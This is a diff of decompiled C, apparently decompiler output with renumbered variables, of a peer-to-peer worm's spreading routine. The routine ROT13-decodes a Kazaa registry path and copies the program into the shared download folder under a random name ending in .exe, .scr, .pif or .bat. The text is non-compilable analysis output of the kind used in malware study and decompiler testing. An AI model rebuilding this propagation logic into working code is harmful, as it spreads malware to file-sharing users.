@@ -20,140 +20,136 @@ void VM_1()
     unsigned int v4;  // [bp-0x190]
     unsigned int v5;  // [bp-0x18c], Other Possible Types: char *
     unsigned int v6;  // [bp-0x188]
-    unsigned int v7;  // [bp-0x186]
     unsigned int v8;  // [bp-0x184], Other Possible Types: char *, unsigned short
     unsigned short v9;  // [bp-0x182]
     unsigned short v10;  // [bp-0x180]
-    char *v12;  // [bp-0x174]
-    char v13;  // [bp-0x170]
-    unsigned int v14;  // [bp-0x16c]
-    char v15;  // [bp-0x168]
-    char v16;  // [bp-0x129]
-    char v17;  // [bp-0x128]
-    char v18;  // [bp-0x28]
-    unsigned int v19;  // [bp-0x8]
-    unsigned int v20;  // [bp-0x4]
-    unsigned int v21;  // [bp+0x0]
-    unsigned int v22;  // [bp+0x4]
-    unsigned int v23;  // [bp+0xc]
-    unsigned int v24;  // [bp+0x10]
-    unsigned int v25;  // [bp+0x14]
-    unsigned int v26;  // [bp+0x1c]
-    unsigned int v27;  // [bp+0x20]
-    unsigned int v28;  // [bp+0x24]
-    unsigned int v29;  // [bp+0x28]
-    unsigned int v30;  // [bp+0x2c]
-    unsigned int v31;  // [bp+0x30]
-    unsigned int v32;  // [bp+0x34]
-    char *v33;  // [bp+0x38]
-    unsigned int v34;  // [bp+0x3c]
-    char *v35;  // ecx
-    char *v36;  // eax
-    unsigned int v37;  // eax
-    unsigned int v38;  // eax
+    char v12;  // [bp-0x170]
+    unsigned int v13;  // [bp-0x16c]
+    char v14;  // [bp-0x168]
+    char v15;  // [bp-0x129]
+    char v16;  // [bp-0x128]
+    char v17;  // [bp-0x28]
+    unsigned int v18;  // [bp-0x8]
+    unsigned int v19;  // [bp-0x4]
+    unsigned int v20;  // [bp+0x0]
+    unsigned int v21;  // [bp+0x4]
+    unsigned int v22;  // [bp+0xc]
+    unsigned int v23;  // [bp+0x10]
+    unsigned int v24;  // [bp+0x14]
+    unsigned int v25;  // [bp+0x1c]
+    unsigned int v26;  // [bp+0x20]
+    unsigned int v27;  // [bp+0x24]
+    unsigned int v28;  // [bp+0x28]
+    unsigned int v29;  // [bp+0x2c]
+    unsigned int v30;  // [bp+0x30]
+    unsigned int v31;  // [bp+0x34]
+    char *v32;  // [bp+0x38]
+    unsigned int v33;  // [bp+0x3c]
+    char *v34;  // eax
+    unsigned int v35;  // eax
+    unsigned int v36;  // eax
+    char *v37;  // eax
+    unsigned short v38;  // dx
     char *v39;  // eax
-    unsigned short v40;  // dx
-    char *v41;  // eax
-    unsigned int v42;  // ac
-    char *v43;  // eax
-    unsigned int v44;  // d
-    unsigned int v45;  // id
-    char *v46;  // eax
+    char *v40;  // eax
+    unsigned int v41;  // d
+    unsigned int v42;  // id
+    unsigned int v43;  // ac
+    char *v44;  // eax
+    unsigned int v45;  // eax
+    unsigned int v46;  // eax
     unsigned int v47;  // eax
-    unsigned int v48;  // eax
-    unsigned int v49;  // eax
+    char *v48;  // ecx
 
-    v20 = &<0x4e6f6e653531383136323130[is_2]|Stack bp0, 1 B>;
-    v19 = 3141592654 ^ &v20;
-    v12 = v35;
-    v14 = 0x100;
-    v36 = GetTickCount();
-    srand(v36);
-    memset(&v15, NULL, 0x40);
-    memset(&v18, NULL, 0x20);
-    CiphStr(&v15, "Fbsgjner\\Xnmnn\\Genafsre");
-    CiphStr(&v18, "QyQve0");
-    memset(&v17, NULL, 0x100);
-    v37 = RegOpenKeyExA(0x80000001, &v15, 0, 1, &v13);
-    if (!v37)
+    v19 = &<0x4e6f6e653531383136323130[is_2]|Stack bp0, 1 B>;
+    v18 = 3141592654 ^ &v19;
+    v13 = 0x100;
+    v34 = GetTickCount();
+    srand(v34);
+    memset(&v14, NULL, 0x40);
+    memset(&v17, NULL, 0x20);
+    CiphStr(&v14, "Fbsgjner\\Xnmnn\\Genafsre");
+    CiphStr(&v17, "QyQve0");
+    memset(&v16, NULL, 0x100);
+    v35 = RegOpenKeyExA(0x80000001, &v14, 0, 1, &v12);
+    if (!v35)
     {
-        v38 = RegQueryValueExA(*((int *)&v13), &v18, NULL, NULL, &v17, &v14);
-        if (!v38)
+        v36 = RegQueryValueExA(*((int *)&v12), &v17, NULL, NULL, &v16, &v13);
+        if (!v36)
         {
-            RegCloseKey(*((int *)&v13));
-            if (v17)
+            RegCloseKey(*((int *)&v12));
+            if (v16)
             {
-                v39 = strlen(&v17);
-                v10 = *((char *)(&v16 + v39));
+                v37 = strlen(&v16);
+                v10 = *((char *)(&v15 + v37));
                 v9 = (char)v10;
-                v40 = ~((char)v9 & (char)v10);
-                tmp_29 = (char)v40;
-                *((char *)&v40) = (char)v40 + 47;
+                v38 = ~((char)v9 & (char)v10);
+                tmp_29 = (char)v38;
+                *((char *)&v38) = (char)v38 + 47;
                 v4 = -2070 & ([D] x86g_calculate_eflags_all(0xd<32>, Conv(8->32, (BitwiseNeg Conv(16->8, dx<2>))), 0x0<32>, 0x0<32>) | 514 | 0x200000) | 2069 & ([D] x86g_calculate_eflags_all(0x1<32>, t29, 0x2f<32>, 0x0<32>) | 514 | 0x200000);
-                if (*((char *)(&v16 + v39)) == 47)
+                if (*((char *)(&v15 + v37)) == 47)
                 {
-                    v41 = strlen(&v17);
-                    *((char *)(&v16 + v41)) = 92;
+                    v39 = strlen(&v16);
+                    *((char *)(&v15 + v39)) = 92;
                     v4 = [D] x86g_calculate_eflags_all(0x0<32>, cc_dep1<4>, 0x0<32>, 0x0<32>) | 514 | 0x200000;
                 }
                 v3 = v4;
-                v44 = (v3 >> 10 == 1 ? -1 : 1);
-                v45 = v3 >> 21 & 1;
-                v42 = v3 >> 18 & 1;
-                v43 = strlen(&v17);
-                tmp_14 = v43;
-                tmp_1087 = *((char *)(&v16 + v43));
-                *((unsigned short *)&v43) = ~(*((char *)(&v16 + v43)));
-                tmp_111 = (char)v43;
-                *((char *)&v43) = (char)v43 + 92;
-                v9 = (unsigned short)v43;
+                v41 = (v3 >> 10 == 1 ? -1 : 1);
+                v42 = v3 >> 21 & 1;
+                v43 = v3 >> 18 & 1;
+                v40 = strlen(&v16);
+                tmp_14 = v40;
+                tmp_1087 = *((char *)(&v15 + v40));
+                *((unsigned short *)&v40) = ~(*((char *)(&v15 + v40)));
+                tmp_111 = (char)v40;
+                *((char *)&v40) = (char)v40 + 92;
+                v9 = (unsigned short)v40;
                 v8 = (char)v9;
-                v4 = -2070 & ([D] x86g_calculate_eflags_all(0xd<32>, Conv(8->32, (BitwiseNeg (Load(addr=stack_base-388, size=1, endness=Iend_LE) | Load(addr=stack_base-386, size=1, endness=Iend_LE)))), 0x0<32>, 0x0<32>) | 514 | v44 & 0x400 | v45 * 0x200000 & 0x200000 | v42 * 0x40000 & 0x40000) | 2069 & ([D] x86g_calculate_eflags_all(0x1<32>, t111, 0x5c<32>, 0x0<32>) | 514 | v44 & 0x400 | v45 * 0x200000 & 0x200000 | v42 * 0x40000 & 0x40000);
+                v4 = -2070 & ([D] x86g_calculate_eflags_all(0xd<32>, Conv(8->32, (BitwiseNeg (Load(addr=stack_base-388, size=1, endness=Iend_LE) | Load(addr=stack_base-386, size=1, endness=Iend_LE)))), 0x0<32>, 0x0<32>) | 514 | v41 & 0x400 | v42 * 0x200000 & 0x200000 | v43 * 0x40000 & 0x40000) | 2069 & ([D] x86g_calculate_eflags_all(0x1<32>, t111, 0x5c<32>, 0x0<32>) | 514 | v41 & 0x400 | v42 * 0x200000 & 0x200000 | v43 * 0x40000 & 0x40000);
                 v3 = tmp_14;
                 if (tmp_1087 != 92)
                 {
                     v2 = v4;
-                    v44 = (v2 >> 10 == 1 ? -1 : 1);
-                    v45 = v2 >> 21 & 1;
-                    v42 = v2 >> 18 & 1;
-                    v46 = strcat(&v17, "\\");
-                    v4 = [D] x86g_calculate_eflags_all(0x0<32>, cc_dep1<4>, 0x0<32>, 0x0<32>) | 514 | v44 & 0x400 | (v2 >> 21 & 1) * 0x200000 & 0x200000 | (v2 >> 18 & 1) * 0x40000 & 0x40000;
-                    v3 = v46;
+                    v41 = (v2 >> 10 == 1 ? -1 : 1);
+                    v42 = v2 >> 21 & 1;
+                    v43 = v2 >> 18 & 1;
+                    v44 = strcat(&v16, "\\");
+                    v4 = [D] x86g_calculate_eflags_all(0x0<32>, cc_dep1<4>, 0x0<32>, 0x0<32>) | 514 | v41 & 0x400 | (v2 >> 21 & 1) * 0x200000 & 0x200000 | (v2 >> 18 & 1) * 0x40000 & 0x40000;
+                    v3 = v44;
                 }
-                v25 = 0xf0000;
-                v28 = &v20;
-                v21 = "QyQve0";
-                v31 = &v17;
-                v30 = &g_4f3294;
-                v33 = v3;
-                v23 = strlen;
-                v24 = v4;
-                v34 = strcat;
-                v27 = "QyQve0";
-                v26 = 138783;
-                v20 = 514 | v44 & 0x400 | v45 * 0x200000 & 0x200000 | v42 * 0x40000 & 0x40000;
-                v22 = 514 | v44 & 0x400 | v45 * 0x200000 & 0x200000 | v42 * 0x40000 & 0x40000;
-                v29 = rand;
-                v20 = 514 | v44 & 0x400 | v45 * 0x200000 & 0x200000 | v42 * 0x40000 & 0x40000;
-                v32 = 514 | v44 & 0x400 | v45 * 0x200000 & 0x200000 | v42 * 0x40000 & 0x40000;
-                v47 = rand();
-                v5 = v47 & 2147483655;
-                if ((v47 & 2147483655) < 0)
+                v24 = 0xf0000;
+                v27 = &v19;
+                v20 = "QyQve0";
+                v30 = &v16;
+                v29 = &g_4f3294;
+                v32 = v3;
+                v22 = strlen;
+                v23 = v4;
+                v33 = strcat;
+                v26 = "QyQve0";
+                v25 = 138783;
+                v19 = 514 | v41 & 0x400 | v42 * 0x200000 & 0x200000 | v43 * 0x40000 & 0x40000;
+                v21 = 514 | v41 & 0x400 | v42 * 0x200000 & 0x200000 | v43 * 0x40000 & 0x40000;
+                v28 = rand;
+                v19 = 514 | v41 & 0x400 | v42 * 0x200000 & 0x200000 | v43 * 0x40000 & 0x40000;
+                v31 = 514 | v41 & 0x400 | v42 * 0x200000 & 0x200000 | v43 * 0x40000 & 0x40000;
+                v45 = rand();
+                v5 = v45 & 2147483655;
+                if ((v45 & 2147483655) < 0)
                 {
                     v8 = (v5 - 1 | ~(7)) + 1;
                     v5 = v8;
                 }
-                v7 = v5;
-                v8 = (&g_4f392c)[v7];
-                v48 = strlen(&v17);
-                strcpy(&(&v17)[v48], v8);
-                strcat(&v17, ".");
-                v49 = rand();
-                v0 = (~(v49 >> 31) + 1 CONCAT v49) /m 6 >> 32;
-                if (!(int)((~(v49 >> 31) + 1 CONCAT v49) /m 6 >> 32))
+                v8 = (&g_4f392c)[v5];
+                v46 = strlen(&v16);
+                strcpy(&(&v16)[v46], v8);
+                strcat(&v16, ".");
+                v47 = rand();
+                v0 = (~(v47 >> 31) + 1 CONCAT v47) /m 6 >> 32;
+                if (!(int)((~(v47 >> 31) + 1 CONCAT v47) /m 6 >> 32))
                 {
 LABEL_353235303537353534373839303630:
-                    strcat(&v17, "ex");
+                    strcat(&v16, "ex");
                     v5 = &g_4f32a0;
                 }
                 else
@@ -178,24 +174,24 @@ LABEL_353235303537353534373839303630:
                         {
                             if (v1 != 1)
                             {
-                                strcat(&v17, "ba");
+                                strcat(&v16, "ba");
                                 v5 = &g_4f32b8;
                                 goto LABEL_353337303939323534313532363130;
                             }
                             else
                             {
-                                strcat(&v17, "pi");
+                                strcat(&v16, "pi");
                                 v5 = &g_4f32b0;
                                 goto LABEL_353337303939323534313532363130;
                             }
                         }
                     }
-                    strcat(&v17, "sc");
+                    strcat(&v16, "sc");
                     v5 = &g_4f32a8;
 LABEL_353337303939323534313532363130:
                 }
-                strcat(&v17, v5);
-                CopyFileA(v12, &v17, 1);
+                strcat(&v16, v5);
+                CopyFileA(v48, &v16, 1);
             }
         }
     }
